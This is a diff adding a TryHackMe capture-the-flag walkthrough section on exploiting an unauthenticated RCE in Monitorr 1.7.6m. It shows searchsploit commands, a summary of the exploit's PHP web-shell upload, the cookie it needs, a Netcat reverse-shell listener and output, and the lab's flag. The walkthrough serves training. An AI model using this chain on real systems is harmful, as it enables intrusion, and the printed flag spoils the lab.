@@ -172,6 +172,115 @@ echo "10.49.87.146 robyns-petshop.thm monitorr.robyns-petshop.thm beta.robyns-pe
 *Figure 3: Successful HTTP response headers confirming local hostname resolution.*
 
 
+# 💥 2. Initial Access (Monitorr RCE)
+
+### 2.1 Monitorr 1.7.6m RCE Exploitation
+
+This write-up documents the exploitation of an Unauthenticated Remote Code Execution (RCE) vulnerability in **Monitorr 1.7.6m** (`monitorr.robyns-petshop.thm`), covering exploit discovery, source code analysis, cookie inspection, gaining initial foothold via reverse shell, and retrieving the first flag.
+
+---
+
+### 2.2 Target Overview
+- **Platform:** TryHackMe (Hard CTF)
+- **Room Name:** Year of the Jellyfish
+- **Target IP:** `10.49.82.103`
+- **Target Subdomain:** `https://robyns-petshop.thm`
+- **Vulnerable Service:** Monitorr 1.7.6m
+- **Exploit-DB ID:** `48980` (`php/webapps/48980.py`)
+
+---
+
+### 2.3 Searching and Downloading the Exploit
+Using `searchsploit`, a public unauthenticated RCE exploit for **Monitorr 1.7.6m** was identified and mirrored into the working directory:
+
+```bash
+searchsploit monitorr
+searchsploit -m php/webapps/48980.py
+```
+
+![Searchsploit Result](screenshots/step1_searchsploit.png)
+*Figure 1: Locating and copying the Monitorr 1.7.6m RCE exploit (`48980.py`) via Searchsploit*
+
+---
+
+### 2.4 Verifying Exploit Usage Syntax
+After confirming the file in the local directory, the script was executed without arguments to check the required input parameters:
+
+```bash
+ls
+python3 48980.py
+```
+
+**Output:**
+```text
+specify params in format: python 48980.py target_url lhost lport
+```
+
+![Exploit Syntax](screenshots/step2_syntax.png)
+*Figure 2: Checking required command-line arguments for `48980.py`*
+
+---
+
+### 2.5. Exploit Code Review
+Inspecting `48980.py` using `nano` revealed how the exploit operates:
+1. Sends a `POST` request to `/assets/php/upload.php` to upload a malicious PHP web shell (`she_ll.php`).
+2. Triggers the payload by sending a `GET` request to `/assets/data/usrimg/she_ll.php`.
+3. Routes traffic through a local Burp Suite proxy (`127.0.0.1:8080`) by default (`proxies=burp`).
+
+![Exploit Code Review](screenshots/step3_code_review.png)
+*Figure 3: Reviewing the source code and proxy configuration inside `48980.py`*
+
+---
+
+### 2.6 Browser Network & Cookie Inspection
+Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer Tools (**Network -> Cookies**) revealed a custom cookie required by the application (`marquee.php`) to validate requests:
+
+- **Cookie Name:** `isHuman`
+- **Cookie Value:** `"1"`
+
+![Network Cookie Inspection](screenshots/step4_cookie_inspection.png)
+*Figure 4: Identifying the `isHuman: "1"` request cookie in Browser Developer Tools*
+
+---
+
+### 2.7 Gaining Initial Access (Reverse Shell)
+After configuring the exploit with the required `isHuman=1` cookie/proxy setup and starting a Netcat listener on port `443`, executing the exploit successfully returned a reverse shell as `www-data`:
+
+```bash
+nc -lvnp 443
+```
+
+**Shell Connection Output:**
+```text
+listening on [any] 443 ...
+connect to from (UNKNOWN) 49138
+www-data@petshop:/var/www/monitorr/assets/data/usrimg$
+```
+
+![Netcat Reverse Shell](screenshots/step5_reverse_shell.png)
+*Figure 5: Receiving the reverse shell connection as `www-data` on port 443*
+
+---
+
+### 6. Retrieving Flag 1
+Navigating to the `/var/www` directory revealed `flag1.txt`, which was read to capture the first flag:
+
+```bash
+cd /var/www
+ls
+cat flag1.txt
+```
+
+**Flag 1:**
+```text
+THM{MjBkOTMyZDgzNGZmOGI0Y2I5NTljNGNl}
+```
+
+![Flag 1 Captured](screenshots/step6_flag1.png)
+*Figure 6: Listing `/var/www` and reading `flag1.txt`*
+
+---
+
 
 ## 💥 2. Initial Access (Monitorr RCE)
 
